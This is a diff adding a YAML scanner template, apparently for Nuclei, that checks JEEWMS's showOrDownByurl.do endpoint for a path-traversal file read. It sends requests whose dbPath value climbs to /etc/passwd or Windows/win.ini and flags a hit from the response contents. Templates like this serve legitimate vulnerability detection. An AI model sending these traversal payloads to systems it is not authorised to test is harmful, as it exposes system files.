@@ -1,0 +1,36 @@
+id: jeewms-showordownbyurl-fileread
+info:
+    name: jeewms-showordownbyurl-fileread
+    author: xlens
+    severity: medium
+    reference:
+        - https://mp.weixin.qq.com/s/ylOuWc8elD2EtM-1LiJp9g
+    tags: xlens-seed,jeewms-showordownbyurl-fileread
+http:
+    - id: linux0
+      method: GET
+      path:
+        - '{{BaseURL}}/systemController/showOrDownByurl.do?down=&dbPath=../../../../../../etc/passwd'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: regex
+          part: body
+          regex:
+            - 'root:[x*]:0:0:'
+    - id: windows0
+      method: GET
+      path:
+        - '{{BaseURL}}/systemController/showOrDownByurl.do?down=&dbPath=../../../../../Windows/win.ini'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - for 16-bit app support
+flow: http(0) || http(1)
